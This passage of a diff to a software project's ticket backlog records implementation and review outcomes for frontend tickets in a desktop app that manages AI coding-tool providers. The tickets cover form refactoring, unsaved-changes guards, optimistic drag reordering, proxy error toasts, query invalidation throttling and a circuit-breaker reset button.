+- Reviewer: No correctness defects found. Checked: getSearchableEndpoints was moved without changes. getSearchableModels never throws: asRecord guards are used everywhere, extractCodexModelName is regex-based and wrapped in try/catch, and grokbuild is excluded. The index is memoized on [sortedProviders, appId]. Search text is lower-cased and newline-joined, so a keyword cannot match across two fields. The count shows only while isFiltering. The FEP-15 drag-disable test still passes. All 4 locales have real translations. The one gap was test coverage: the component tests covered Claude and Codex model-id matches but not OpenClaw, which acceptance criterion 1 names. I added an OpenClaw component test that checks the card filter and the '1 of 2' count. Minor points left as is: (1) the aria-live span is mounted conditionally, so a screen reader may not announce the first count; (2) Claude ANTHROPIC_DEFAULT_*_MODEL_NAME display names are not indexed, although OpenCode and OpenClaw catalog names are; (3) the extra Claude Desktop route-model indexing goes beyond the spec but is harmless.
+
 #### FEP2-08
 
 **Extract a ProviderKeyField component and providerKey helpers from ProviderForm's triplicated OpenCode/OpenClaw/Hermes blocks**
 
 - Type: refactor · Priority: P2 · Effort: M · Review value 3/5, confidence 5/5 (evidence lens: accept, design lens: accept)
 - Reissued from phase-1 backlog ticket FEP-10
-- Batch: C25 (L7_fep) · Status: planned
+- Batch: C25 (L7_fep) · Status: done (review approved)
 - Files: `src/components/providers/forms/helpers/providerKey.ts (new)`, `src/components/providers/forms/ProviderKeyField.tsx (new)`, `src/components/providers/forms/ProviderForm.tsx (handleSubmit 1057-1140, beforeNameSlot 1815-2021; overlaps FEP2-09 in the adjacent handleSubmit region - land first)`, `tests/components/providerKey.test.ts (new)`, `tests/components/ProviderKeyField.test.tsx (new)`
 
 **Problem.** ProviderForm.tsx repeats the provider-key logic three times. Validation in handleSubmit: `keyPattern` at 1059 followed by three near-identical required/invalid/loading/duplicate blocks for opencode/openclaw/hermes (~1059-1140). Rendering in beforeNameSlot (~1816-2022): three copies of the same Input + sanitize-on-change (`toLowerCase().replace(...)`) + error/hint/locked-hint markup, differing only in i18n keys and defaultValues. Any fix (e.g. the duplicate check order) must be made in six places, and ProviderForm is 2516 lines.
@@ -1821,12 +2252,17 @@ Delete the create_backup tests (:920-1018); database/backup.rs has its own backu
 
 **Review notes.** Both accept: triplicated validation (ProviderForm.tsx:1057-1140) and three ~65-line render blocks (1815-2021) verified. Used the design lens's tightened API, which records the exact i18n/defaultValue asymmetry (hermes keys carry defaultValues) and keeps the opencode-only modelsRequired check and the OMO guard inline (also flagged by the evidence lens). Land first in the ProviderForm lane.
 
+**Implementation outcome.** done (review approved) — batch C25; commits 9ebbb41.
+
+- Implementer: Added helpers/providerKey.ts (pattern, sanitizer, validateProviderKey with the same check order, PROVIDER_KEY_I18N holding the exact keys and defaultValues, translateProviderKeyMessage) and ProviderKeyField.tsx. ProviderForm shrank from 2516 to 2293 lines and has no inline key regex; the modelsRequired soft issue and the OMO skip stay inline. Tests: providerKey.test.ts, ProviderKeyField.test.tsx (pins keys and defaults per app) and a new ProviderForm.providerKey.test.tsx (required/invalid/loading/duplicate toasts for all 3 apps plus the OMO skip).
+- Reviewer: None. The validation order is unchanged (required, invalid, loading, duplicate; duplicate only applies when the key is not locked). The DOM conditions for the hint, error and locked-hint text are equivalent to the old inline code. The i18n keys and defaultValues match the old code exactly, including the Hermes defaults and the defaultValue-less required/invalid/duplicate keys, and providerKey.test.ts pins them. The modelsRequired soft issue and the OMO skip are still inline. ProviderForm shrank by 223 lines and contains no inline key regex. Every branch of validateProviderKey is covered.
+
 #### FEP2-13
 
 **Ask before discarding unsaved edits when closing the Add/Edit provider panel**
 
 - Type: feature · Priority: P2 · Effort: M · Review value 3/5, confidence 3/5 (evidence lens: revise, design lens: revise)
-- Batch: C25 (L7_fep) · Status: planned
+- Batch: C25 (L7_fep) · Status: done (review added fixes)
 - Files: `src/components/providers/forms/ProviderForm.tsx (ProviderFormProps.onDirtyChange, <form> onInputCapture, reset after preset change/submit, unmount cleanup; overlaps FEP2-01/02/06/08/09 in other regions)`, `src/components/providers/forms/ProviderPresetSelector.tsx (data-dirty-ignore on the preset search input; overlaps FEP2-15)`, `src/components/providers/EditProviderDialog.tsx`, `src/components/providers/AddProviderDialog.tsx (FullScreenPanel onClose ~359, footer Cancel buttons 319-323 and 338-342, ProviderForm onCancel 382/398)`, `src/hooks/useDiscardChangesGuard.ts (new)`, `src/i18n/locales/en.json`, `src/i18n/locales/zh.json`, `src/i18n/locales/zh-TW.json`, `src/i18n/locales/ja.json`, `tests/hooks/useDiscardChangesGuard.test.tsx (new)`, `tests/components/EditProviderDialog.test.tsx`, `tests/components/AddProviderDialog.test.tsx`
 
 **Problem.** The Add/Edit provider panels close instantly and discard everything. FullScreenPanel.tsx:69-93 closes on Escape whenever focus is not in a text field (isTextEditableTarget skip at ~78-80, so e.g. after clicking a Switch, a preset button or empty space) and its back button calls onClose (~137-141); EditProviderDialog.tsx:216 and AddProviderDialog.tsx:359 pass `onClose={() => onOpenChange(false)}`, and AddProviderDialog's two footer Cancel buttons (app-specific footer 319-323, universal-tab footer 338-342) call onOpenChange(false) directly. ProviderForm's onCancel is wired the same way (EditProviderDialog.tsx:236, AddProviderDialog.tsx:382/398) but is not rendered because both dialogs pass showButtons={false}. ProviderForm only reads `isSubmitting` from formState (ProviderForm.tsx:369); there is no dirty tracking anywhere in src/components/providers (grep isDirty/unsaved/discard finds nothing). One stray Esc, back click or Cancel after editing a long JSON config, model list or API key throws the work away.
@@ -1849,13 +2285,18 @@ Delete the create_backup tests (:920-1018); database/backup.rs has its own backu
 
 **Review notes.** Feature confirmed absent by both lenses (no isDirty/unsaved/discard in src/components/providers). Merged the two lenses' additions: both AddProviderDialog footer Cancel buttons (319-323, 338-342, checked) are guarded, ProviderForm.onCancel is unused (showButtons={false}), the dirty flag resets on unmount (Radix Tabs unmount the form), the preset-search input is excluded via data-dirty-ignore, ConfirmDialog zIndex='top' (prop exists), and there is a hook unit test. Confidence 3: only the mocked JsonEditor can be tested here.
 
+**Implementation outcome.** done (review added fixes) — batch C25; commits 930eef1; review fixes 41badec.
+
+- Implementer: Added ProviderForm onDirtyChange (form onInputCapture, ignores [data-dirty-ignore], cleared on preset apply, after a successful save and on unmount), data-dirty-ignore on the preset search input, src/hooks/useDiscardChangesGuard.ts, and guard wiring in Edit/AddProviderDialog: panel onClose, form onCancel and both footer Cancel buttons; saving still closes directly. The existing Edit/AddProviderDialog tests mock ProviderForm, so the acceptance flows are tested in a new tests/components/ProviderDialogs.discardChanges.test.tsx that renders the real dialogs and form, plus tests/hooks/useDiscardChangesGuard.test.tsx; the two existing dialog test files are unchanged and still pass.
+- Reviewer: One real gap, now fixed. Dirty tracking relies on bubbling native input events, but CodeMirror (the real JsonEditor) handles paste, Enter, Backspace/Delete, undo/redo, cut and drop itself and calls preventDefault, so no input event fires. I checked this in @codemirror/view 6.38.2: runHandlers calls event.preventDefault() and doPaste dispatches with userEvent 'input.paste'. Result before the fix: pasting a whole config into the JSON editor, or only deleting lines, left the form clean, and Escape, the back button or Cancel threw the edit away without asking. That is the main scenario this ticket targets, and the implementer's tests missed it because they use the textarea mock. Fix: JsonEditorImpl now re-emits a bubbling 'input' event from view.dom for doc changes that carry a CodeMirror userEvent annotation. Programmatic value syncs and the Format button have no annotation, so opening a provider still does not mark it dirty. No other src code listens for onInput or native input events above a JsonEditor. New test tests/components/JsonEditorUserInput.test.tsx uses the real CodeMirror; it fails without the fix and passes with it. The rest checks out. Escape inside the ConfirmDialog is consumed (Radix preventDefault, which FullScreenPanel honours), and the dialog's z-index (z-[110]) is above the panel's (z-[60]). Radix Select/Switch fire hidden-input change/click events, not input events, so there are no false positives. A failed save leaves the form dirty because onSubmit throws before setUserEdited(false). Unmount, preset changes and successful saves reset the flag. Remaining documented limits: Switch/Select changes and button-only edits (add or remove a model row, fetch models) are not tracked.
+
 #### FEP2-07
 
 **Make provider drag reordering optimistic with rollback, and use ja-JP collation for the name tie-break**
 
 - Type: perf · Priority: P2 · Effort: S · Review value 2/5, confidence 4/5 (evidence lens: accept, design lens: accept)
 - Reissued from phase-1 backlog ticket FEP-16
-- Batch: C26 (L7_fep) · Status: planned
+- Batch: C26 (L7_fep) · Status: done (review approved)
 - Files: `src/hooks/useDragSort.ts`, `tests/hooks/useDragSort.test.tsx`
 
 **Problem.** useDragSort.ts:53-100 `handleDragEnd` awaits `providersApi.updateSortOrder(updates, appId)` and then `invalidateQueries(['providers', appId])` before the list reflects the drop; there is no `setQueryData`, so after the dnd-kit drop animation the card snaps back to its old slot until the backend write + refetch (which re-reads live config for additive apps) completes - a visible jump, worse with many providers. The name tie-break locale (useDragSort.ts:21-26) maps zh -> zh-CN, zh-TW -> zh-TW and everything else to en-US, so Japanese users get en-US collation for kana/kanji names.
@@ -1874,12 +2315,17 @@ Delete the create_backup tests (:920-1018); database/backup.rs has its own backu
 
 **Review notes.** Both accept: handleDragEnd awaits updateSortOrder + invalidate with no setQueryData, and the locale map sends 'ja' to en-US. Used the design lens's exact ProvidersQueryData cache transform. Removes a visible snap-back during the IPC round trip; complementary to SVP2-09 (backend batching).
 
+**Implementation outcome.** done (review approved) — batch C26; commits 119db07.
+
+- Implementer: handleDragEnd cancels in-flight provider fetches and writes the new sortIndex values into the ProvidersQueryData cache before awaiting updateSortOrder. On failure it restores the snapshot, keeps the error toast and refetches; the success path is unchanged (invalidates providers and failoverQueue, refreshes the tray, shows the toast). The locale map now sends 'ja' to ja-JP. Tests use a deferred updateSortOrder mock, a rejection rollback case, and a 一/亜 pair that sorts differently under ja-JP and en-US.
+- Reviewer: None. The order is correct: cancelQueries runs before the snapshot and setQueryData. Setting the data before cancelling would let the cancel's revert undo the optimistic write. The cache transform matches ProvidersQueryData and keeps currentProviderId and providers not in the update. On failure the snapshot is restored, the error toast still shows and the list refetches. The success path still invalidates providers and failoverQueue, refreshes the tray and shows the toast. ja maps to ja-JP. The tests are real: a deferred mock checks the cache before the call resolves, a rejection test checks the rollback, and a 一/亜 pair checks ja-JP versus en-US order. Accepted edge case: a 10 s refetchInterval tick that lands mid-write can briefly show the old order until the success invalidation runs. This is standard for optimistic updates and outside the spec.
+
 #### FEP2-16
 
 **Add a provider-preset invariant test suite covering all app preset lists (including a hidden-preset tripwire)**
 
 - Type: test · Priority: P2 · Effort: S · Review value 3/5, confidence 5/5 (evidence lens: accept, design lens: revise)
-- Batch: C26 (L7_fep) · Status: planned
+- Batch: C26 (L7_fep) · Status: done (review approved)
 - Files: `tests/config/providerPresetInvariants.test.ts (new)`
 
 **Problem.** Preset lists are large hand-edited arrays (openclawProviderPresets.ts alone is 2400+ lines; also claude, claudeDesktop, codex, gemini, opencode, hermes in src/config) and only some vendors have tests (tests/config/*Presets.test.ts per vendor). Nothing checks global invariants: unique names per app, valid URLs, Codex TOML that parses, Claude `${...}` placeholders that have templateValues, valid categories, OpenClaw primary-model refs that exist in the preset's models. There is also a latent index bug: ProviderForm.tsx:673-679 builds Claude preset ids as `claude-${index}` AFTER `.filter((p) => !p.hidden)`, while useProviderCategory.ts:48-90 and AddProviderDialog.tsx:134-150/174-231 decode the id with parseInt into the UNFILTERED arrays. `hidden?: boolean` exists only as a type (claudeProviderPresets.ts:69); the first preset marked hidden would silently shift every later preset's category/official-seed lookup.
@@ -1897,6 +2343,11 @@ Delete the create_backup tests (:920-1018); database/backup.rs has its own backu
 
 **Review notes.** Both lenses verified the latent filtered-index coupling and that no preset sets hidden, and both re-ran the invariants at HEAD with an esbuild bundle (0 violations). Both corrected (e): category is optional (two Codex presets have none). Used the design lens's broader scope (claude-desktop list, placeholders for every app with templateValues, synthetic-violation tests) and the evidence lens's prefix-stripping rule for OpenClaw primary model refs (rebaseOpenClawModelRef).
 
+**Implementation outcome.** done (review approved) — batch C26; commits 6aeb6c5.
+
+- Implementer: New tests/config/providerPresetInvariants.test.ts runs checks (a)-(g) over all 7 preset arrays (70/67/63/20/59/59/60 presets); each check is a helper that returns violation messages and is also run against synthetic bad input. One narrowing per the ticket's risk note: an empty websiteUrl/apiKeyUrl counts as 'no link', because Gemini's '自定义' custom template has websiteUrl: ""; no preset data was changed.
+- Reviewer: None. Checks (a) to (g) run over all 7 preset arrays and pass at HEAD. Every helper is also run against a synthetic bad input with a specific message: duplicate name, http/unparsable/non-string URL, invalid TOML, unmatched ${VAR}, unknown category (including an inherited key such as toString), unresolved OpenClaw primary ref, and hidden:true. The OpenClaw prefix stripping matches rebaseOpenClawModelRef: it strips up to the first '/', or takes the whole ref if there is none. The ProviderCategory record breaks the build if the category union changes. The tripwire's claim about the filter-then-index coupling checks out against ProviderForm.tsx:674 and useProviderCategory.ts:54. The one narrowing (an empty websiteUrl or apiKeyUrl counts as no link, because of Gemini's custom template) has a comment and follows the ticket's risk note. No preset data was changed.
+
 ### FEA — Frontend: app shell & feature pages
 
 #### FEA2-01
@@ -1904,7 +2355,7 @@ Delete the create_backup tests (:920-1018); database/backup.rs has its own backu
 **Show the real error text in proxy-settings toasts, drop duplicate toasts and use one app-label helper**
 
 - Type: fix · Priority: P1 · Effort: M · Review value 4/5, confidence 4/5 (evidence lens: revise, design lens: revise)
-- Batch: C28 (L8_fea) · Status: planned
+- Batch: C28 (L8_fea) · Status: done (review approved)
 - Files: `src/lib/query/proxy.ts`, `src/hooks/useGlobalProxy.ts`, `src/components/proxy/ProxyPanel.tsx`, `src/components/proxy/AutoFailoverConfigPanel.tsx`, `src/components/settings/GlobalProxySettings.tsx`, `src/components/proxy/ProxyToggle.tsx`, `src/components/proxy/FailoverToggle.tsx`, `src/lib/query/failover.ts`, `src/components/sessions/utils.ts (one line: getProviderLabel delegates to getAppLabel)`, `src/utils/appLabel.ts (new)`, `tests/utils/appLabel.test.ts (new)`, `tests/lib/proxyMutationToasts.test.tsx (new)`, `tests/components/GlobalProxySettings.test.tsx`
 
 **Problem.** Tauri invoke() rejects with a plain string (update_global_proxy_config / update_proxy_config_for_app return Result<(), String>, src-tauri/src/commands/proxy.rs:106-111,159-164, and proxyApi does not wrap the rejection, src/lib/api/proxy.ts:82-94), but several proxy hooks read `error.message`. (1) src/lib/query/proxy.ts:54-58 and :93-97 (useUpdateGlobalProxyConfig / useUpdateAppProxyConfig): `onError: (error: Error) => { toast.error(t('proxy.settings.toast.saveFailed', { error: error.message })) }` -> users see 'Save failed: ' with no reason. src/hooks/useGlobalProxy.ts:74-76 (useTestProxy, `toast.error(error.message)`) shows an empty toast for a rejected test_proxy_url, and :88-92 (useScanProxies, scanFailed with `error.message`) loses the reason too. useSetGlobalProxyUrl (:43-50) already handles strings, and setGlobalProxyUrl (src/lib/api/globalProxy.ts:50-57) wraps the string in an Error, but testProxyUrl/scanLocalProxies (:65-85) do not. (2) The two proxy-config hooks also toast on success (proxy.ts:50 and :84 `toast.success(t('proxy.settings.toast.saved'))`) and their only callers (grep: ProxyPanel.tsx:52 and AutoFailoverConfigPanel.tsx:22) toast again: ProxyPanel.handleLoggingChange (:101-119), handleSaveBasicConfig (:180-194) and AutoFailoverConfigPanel.handleSave (:161-184). Every save shows two success toasts (en: 'Routing configuration saved' twice, since proxy.settings.toast.saved and proxy.settings.configSaved have the same text), and every failure shows two error toasts: the hook's with an empty reason, plus ProxyPanel's generic configSaveFailed / logging.failed which drop the error (AutoFailoverConfigPanel's own toast does append String(e)). (3) GlobalProxySettings.tsx:103-117 awaits setMutation/testMutation/scanMutation.mutateAsync without try/catch (handleKeyDown :135-139 calls handleSave() un-awaited too). mutateAsync rethrows after onError, so every failed save, test or scan is an unhandled promise rejection from the click handler. (4) App labels: ProxyPanel.tsx:78-84 passes `app: appType` to the takeover toast, so users read 'grokbuild routing enabled'. ProxyToggle.tsx:35-44, FailoverToggle.tsx:36-43 and lib/query/failover.ts:182-189 hand-roll ternary chains with a catch-all ('OpenCode' / 'Gemini') instead of the existing apps.* keys (en.json apps: claude, claude-desktop, codex, gemini, grokbuild='Grok Build', opencode, openclaw, hermes). The same lookup already exists as getProviderLabel in src/components/sessions/utils.ts:112-119.
@@ -1927,12 +2378,17 @@ Delete the create_backup tests (:920-1018); database/backup.rs has its own backu
 
 **Review notes.** Both lenses revise; facts agree. Took the design version (getAppLabel replaces the identical sessions/utils.ts getProviderLabel, explicit {description} error-toast form, i18next.createInstance for the label test, invoke-mock test pattern) and the evidence lens's backend citation (commands/proxy.rs Result<(), String>, proxyApi not wrapping). Both corrected that AutoFailoverConfigPanel already appends String(e), so only ProxyPanel's toasts drop the reason. Value raised to 4: every failed proxy save today shows an empty reason plus a duplicate toast.
 
+**Implementation outcome.** done (review approved) — batch C28; commits 70d9e42, 6833e7c.
+
+- Implementer: The two proxy-config mutation hooks no longer toast; ProxyPanel and AutoFailoverConfigPanel error toasts now carry extractErrorMessage(error) as the description, useTestProxy and useScanProxies extract the rejected string, and GlobalProxySettings catches failed save/test/scan (a failed save keeps the form dirty). New src/utils/appLabel.ts getAppLabel replaces the label ternaries in ProxyToggle, FailoverToggle, ProxyPanel and failover.ts, and getProviderLabel now delegates to it; tests in tests/utils/appLabel.test.ts, tests/lib/proxyMutationToasts.test.tsx (incl. an extra ProxyPanel case) and tests/components/GlobalProxySettings.test.tsx.
+- Reviewer: No defects. The two proxy-config hooks keep only their invalidations, so their callers own the toasts. ProxyPanel's logging and listen-address saves and AutoFailoverConfigPanel's save now show a single error toast with {description: extractErrorMessage(e) \|\| common.unknown}. useTestProxy and useScanProxies extract the string the backend rejected with. GlobalProxySettings catches failures from save, test and scan; a failed save keeps the form dirty and handleKeyDown uses void. getAppLabel replaces every hand-written app-label ternary in ProxyToggle, FailoverToggle, failover.ts, ProxyPanel (the toast plus the takeover row label) and the useProxyStatus takeover toast, and getProviderLabel now delegates to it. The literal appLabel="Grok Build" props on ProxyPanel's ProviderQueueGroup are constants, not ternaries, so they are fine. Minor non-blocking churn: tests/components/GlobalProxySettings.test.tsx had 3 existing lines reformatted by prettier.
+
 #### FEA2-03
 
 **Stop re-rendering the whole App on every 2 s proxy-status poll and prune dead useProxyStatus members**
 
 - Type: perf · Priority: P2 · Effort: M · Review value 3/5, confidence 4/5 (evidence lens: revise, design lens: revise)
-- Batch: C28 (L8_fea) · Status: planned
+- Batch: C28 (L8_fea) · Status: done (review approved)
 - Files: `src/hooks/useProxyStatus.ts`, `src/lib/api/proxy.ts (add stopProxyServer only; no deletions)`, `src/App.tsx`, `src/components/proxy/FailoverToggle.tsx`, `tests/hooks/useProxyStatus.test.tsx`, `tests/components/SettingsDialog.test.tsx (drop removed members from the useProxyStatus mock)`
 - Depends on: FEA2-01
 
@@ -1955,13 +2411,18 @@ Delete the create_backup tests (:920-1018); database/backup.rs has its own backu
 
 **Review notes.** Both lenses revise identically on substance: 5 (not 6) mutation observers, add the missing proxyApi.stopProxyServer, drop step 6 (deleting TS-only wrappers conflicts with QA2-02's registered->invoked guard and SVP2-10). Took the design proposal (module-level select fn, queryOptions typing, exact App.tsx wiring) and test plan, plus the evidence note that App.test.tsx's MSW proxy handlers must stay green. Step 6 reworded because FEA2-14 is rejected: the dead proxyApi wrappers stay, flagged for QA2-02.
 
+**Implementation outcome.** done (review approved) — batch C28; commits c7caed8.
+
+- Implementer: useProxyStatus.ts exports proxyStatusQueryOptions and proxyTakeoverQueryOptions (queryOptions) plus useProxyRuntime (module-level select, structurally shared) and useProxyTakeoverStatus. App.tsx and FailoverToggle use these instead of useProxyStatus. useProxyStatus now does all IPC through proxyApi (new stopProxyServer wrapper), no longer imports invoke, drops switchProxyProvider/checkRunning/checkTakeoverActive/isTakeoverActive and uses getAppLabel. No proxyApi wrapper removed. A render-count test (with a control observer) failed with structural sharing switched off and passes with it on.
+- Reviewer: No defects. proxyStatusQueryOptions and proxyTakeoverQueryOptions use queryOptions(). useProxyRuntime uses a module-level select that is structurally shared. App.tsx and FailoverToggle read only `data` from useProxyRuntime and useProxyTakeoverStatus. useProxyStatus no longer imports invoke, does all IPC through proxyApi (new stopProxyServer wrapper), and has dropped the 4 dead members. No proxyApi wrapper was removed. I confirmed the render-count test catches a regression: with structuralSharing:false it fails (expected 3 to be 2), and it passes as committed.
+
 #### FEA2-07
 
 **Throttle and narrow usage-dashboard invalidations and de-duplicate profile-apply invalidations**
 
 - Type: perf · Priority: P2 · Effort: M · Review value 3/5, confidence 4/5 (evidence lens: accept, design lens: revise)
 - Reissued from phase-1 backlog ticket FEA-08
-- Batch: C29 (L8_fea) · Status: planned
+- Batch: C29 (L8_fea) · Status: done (review added fixes)
 - Files: `src/lib/query/usage.ts`, `src/hooks/useUsageEventBridge.ts`, `src/components/usage/UsageDashboard.tsx`, `src/components/UsageScriptModal.tsx (4 literal ['usage', id, app] keys -> usageKeys.script)`, `src/lib/query/profiles.ts`, `src/App.tsx`, `tests/hooks/useUsageEventBridge.test.tsx (new)`, `tests/lib/usageInvalidation.test.ts (new)`
 
 **Problem.** (1) src/hooks/useUsageEventBridge.ts:23-27 runs `queryClient.invalidateQueries({ queryKey: usageKeys.all })` on every `usage-log-recorded` event. The backend coalesces only 200 ms (src-tauri/src/usage_events.rs:22-23 DEBOUNCE_WINDOW), so under steady proxy traffic every mounted dashboard query (summary-by-app, trends, provider-stats, model-stats, logs, detail, pricing) refetches up to 5x per second, and because invalidateQueries defaults to cancelRefetch: true, slow aggregation queries are cancelled on the frontend and re-issued while the backend keeps executing the abandoned ones. usageKeys.all (['usage']) is also the prefix of `usageKeys.script(providerId, appType)` = ['usage', providerId, appType] (src/lib/query/usage.ts:129-130), the provider usage-script queries that call third-party endpoints (src/lib/query/queries.ts:241-271, staleTime 5 min). Every usage event marks them stale, so returning from the dashboard to the provider list re-runs every provider's usage script. The same over-broad invalidation is used by the pricing mutations (usage.ts:322-324, :333-335) and changeRefreshInterval (UsageDashboard.tsx:126). The script key is additionally hand-written as a literal ['usage', provider.id, appId] in src/components/UsageScriptModal.tsx:550,599,629,671. (2) Profile apply invalidates twice: App.tsx:452-463 (`profile-applied` handler, emitted by commands/profile.rs:87 for every apply) and useApplyProfileMutation.onSuccess (src/lib/query/profiles.ts:120-131) both invalidate ['profiles'], ['mcp','all'] and the whole ['skills'] prefix, which includes ['skills','discoverable'] (src/hooks/useSkills.ts:58, staleTime Infinity, fetched from GitHub repos) and the skills.sh search (:347) that profile apply cannot change.
@@ -1983,12 +2444,17 @@ Delete the create_backup tests (:920-1018); database/backup.rs has its own backu
 
 **Review notes.** Evidence accept, design revise; both corrected the backend path to src-tauri/src/usage_events.rs. Took the design proposal: a dedicated ['usage','script',...] key namespace plus a 'not script' predicate (verified the only literal ['usage', provider.id, appId] keys are UsageScriptModal.tsx:550/599/629/671; every other reader and the tests use usageKeys.script), cancelRefetch:false so in-flight aggregations are not abandoned, and an explicit split of profile-apply invalidations. This avoids the segment allowlist silently missing the new usage segments FTR2-01/03/12/14 and DB2-11/12/13 add to lib/query/usage.ts.
 
+**Implementation outcome.** done (review added fixes) — batch C29; commits ec164be; review fixes db64592.
+
+- Implementer: The script key is now ['usage','script',providerId,appType]. A new invalidateUsageDashboard (usageKeys.all with a 'not script' predicate and cancelRefetch:false) is used by the event bridge (1s leading-window throttle, timer cleared on unmount), the pricing mutations and changeRefreshInterval. invalidateAfterProfileApplied in profiles.ts now runs the App profile-applied handler (skills narrowed to installed/unmanaged), and useApplyProfileMutation now only invalidates providers/claude and providers/codex and updates the tray menu.
+- Reviewer: The implementation meets all acceptance criteria. The script key is now ['usage','script',pid,app] and every reader uses the factory (grep finds no literal ['usage', ...] keys). invalidateUsageDashboard combines a 'not script' predicate with cancelRefetch:false. The bridge throttles to a 1s leading window, clears its timer on unmount, and uses useTauriEvent. The pricing mutations and changeRefreshInterval use the new helper. invalidateAfterProfileApplied narrows skills to installed/unmanaged, and the mutation now keeps only providers/claude, providers/codex and the tray update. The tests assert real behaviour.  One regression, now fixed: apply_profile sends profile-applied from a spawned task after proxy_service.stop() whenever no takeover is active. Graceful shutdown can wait up to 5s while requests are in flight. Because the mutation no longer invalidates ['profiles'], the ProfileSwitcher kept showing the previous profile for that time after the success toast. The fix makes onSuccess write the applied id into the cached currentIds with setQueryData (no extra fetch, so the de-duplication stays intact). The event's invalidation still replaces it with backend data. The scope-to-field map moved from ProfileSwitcher to lib/api/profiles (CURRENT_PROFILE_ID_KEY) so both use the same one. Added a test and confirmed it fails without the fix.  Accepted by design and not changed: with cancelRefetch:false, an invalidation that lands during a slow (>~1s) aggregation fetch is merged into that fetch, so the last log of a burst can be missing until the next event or the 30s poll. The spec asks for this behaviour.
+
 #### FEA2-04
 
 **Show circuit-breaker health and a Reset button for each provider in the failover queue**
 
 - Type: feature · Priority: P2 · Effort: M · Review value 3/5, confidence 4/5 (evidence lens: accept, design lens: revise)
-- Batch: C28 (L8_fea) · Status: planned
+- Batch: C28 (L8_fea) · Status: done (review approved)
 - Files: `src/components/proxy/FailoverQueueManager.tsx`, `src/lib/query/failover.ts`, `src/i18n/locales/en.json`, `src/i18n/locales/zh.json`, `src/i18n/locales/zh-TW.json`, `src/i18n/locales/ja.json`, `tests/components/FailoverQueueManager.test.tsx (new)`
 
 **Problem.** failoverApi.resetCircuitBreaker (src/lib/api/failover.ts:34-40) has no caller in src (grep), although the backend command reset_circuit_breaker (src-tauri/src/commands/proxy.rs:344-421) resets the persisted health row, resets the in-memory breaker and, when takeover + auto failover are on, switches back to the restored provider if it has a higher queue priority (a phase-2 known follow-up: wire it into a feature). Breaker state is only visible on provider cards (ProviderHealthBadge, ProviderCard.tsx:453-458, gated by isProxyRunning && isInFailoverQueue). The failover queue in Settings (FailoverQueueManager.tsx QueueItem :245-311) shows only the index, name and a delete button. A user whose primary provider tripped the breaker after a transient outage (or a key they have since fixed) must wait circuitTimeoutSeconds or restart the proxy to get it back, and cannot see in the queue which entries are open. The icon-only add button at FailoverQueueManager.tsx:202-213 has no accessible name.
@@ -2010,12 +2476,17 @@ Delete the create_backup tests (:920-1018); database/backup.rs has its own backu
 
 **Review notes.** Evidence accept, design revise; no factual conflict. Verified resetCircuitBreaker has no caller and no reset UI exists. Took the design version: reset visibility handles stats === null (no breaker yet), providerName passed through mutation variables for the success toast, concrete English strings for the 3 keys, and a 4-case test (incl. rejection) with the missing get_auto_failover_enabled handler added in-test. Parenthesised needsReset for clarity. Builds on phase-1 SVP-19 (breaker stats) without duplicating it.
 
+**Implementation outcome.** done (review approved) — batch C28; commits f3caad6.
+
+- Implementer: Added useResetCircuitBreaker in lib/query/failover.ts: it invalidates health, breaker stats, failoverQueue, providers and proxyStatus, and shows a success toast or one with the backend reason. Queue items poll health and stats only while enabled, show ProviderHealthBadge plus a RotateCcw reset button when unhealthy, failing or breaker not closed, and the add button has an aria-label. 3 new keys in all 4 locales; tests are in tests/components/FailoverQueueManager.test.tsx.
+- Reviewer: No defects. useResetCircuitBreaker invalidates providerHealth, circuitBreakerStats, failoverQueue, providers/appType and proxyStatus, and shows the success toast or a failure toast with the backend string. QueueItem polls health and stats only while !disabled, shows ProviderHealthBadge, and shows the reset button when health is unhealthy, has failures > 0, or stats.state is not closed (a null stats is handled). The button has an aria-label and is disabled while the reset is pending. The add button gained an aria-label and a title. The 3 keys have real translations in all 4 locales. All 4 test cases from the plan are present, plus an add-button case.
+
 #### FEA2-05
 
 **Export a session transcript as Markdown (save via native dialog or copy to clipboard)**
 
 - Type: feature · Priority: P2 · Effort: M · Review value 3/5, confidence 4/5 (evidence lens: revise, design lens: revise)
-- Batch: C30 (L8_fea) · Status: planned
+- Batch: C30 (L8_fea) · Status: done (review added fixes)
 - Files: `src/components/sessions/sessionMarkdown.ts (new)`, `src/components/sessions/SessionManagerPage.tsx`, `src/lib/api/usage.ts (saveTextExport gains an optional format argument)`, `src-tauri/src/commands/import_export.rs`, `src/i18n/locales/en.json`, `src/i18n/locales/zh.json`, `src/i18n/locales/zh-TW.json`, `src/i18n/locales/ja.json`, `tests/msw/handlers.ts (default save_text_export handler)`, `tests/components/sessionMarkdown.test.ts (new)`, `tests/components/SessionManagerPage.test.tsx`
 
 **Problem.** The session manager can view, resume (macOS only) and delete sessions and copy single messages (handleCopy / handleMessageCopy, SessionManagerPage.tsx:393-416), but cannot export a whole transcript: grep for markdown/export in src/components/sessions/* and src/lib/api/sessions.ts finds nothing. Users who want to archive or share a Claude/Codex/Gemini conversation must copy messages one by one. The pieces exist: messages are already loaded by useSessionMessagesQuery (SessionManagerPage.tsx:323-327; SessionMessage {role, content, ts?} and SessionMeta in src/types.ts:456-472), role/provider labels exist (sessions/utils.ts getRoleLabel :140, getProviderLabel :112), and the backend has a safe dialog-driven writer, save_text_export (src-tauri/src/commands/import_export.rs:110-142, wrapped by usageApi.saveTextExport in src/lib/api/usage.ts:146-151; path only from the native dialog, 50 MB cap via ensure_text_export_size). But it hard-codes `.add_filter("CSV", &["csv"])` (:126), so on platforms that enforce the filter a .md default name would be saved as CSV. (The same feature is also proposed as APP2-16 and FTR2-04; only one should be scheduled.)
@@ -2039,12 +2510,17 @@ Delete the create_backup tests (:920-1018); database/backup.rs has its own backu
 
 **Review notes.** Both lenses revise. Design lens wins on the proposal: an explicit, allow-listed optional `format` parameter instead of sniffing the file extension; both lenses agree to reuse usageApi.saveTextExport rather than add a second wrapper. Kept the evidence lens's additions: default MSW save_text_export handler (strict mock, none exists) and the doc-comment update; made the invoke payload keys literal so the IPC contract test sees `format`. CROSS-AREA DUPLICATE of APP2-16 and FTR2-04 - schedule exactly one; FTR reviewers already recommend this one. APP2-16's spawn_blocking move of the other file dialogs is an independent fix.
 
+**Implementation outcome.** done (review added fixes) — batch C30; commits 9e8ff8b; review fixes b288c7d.
+
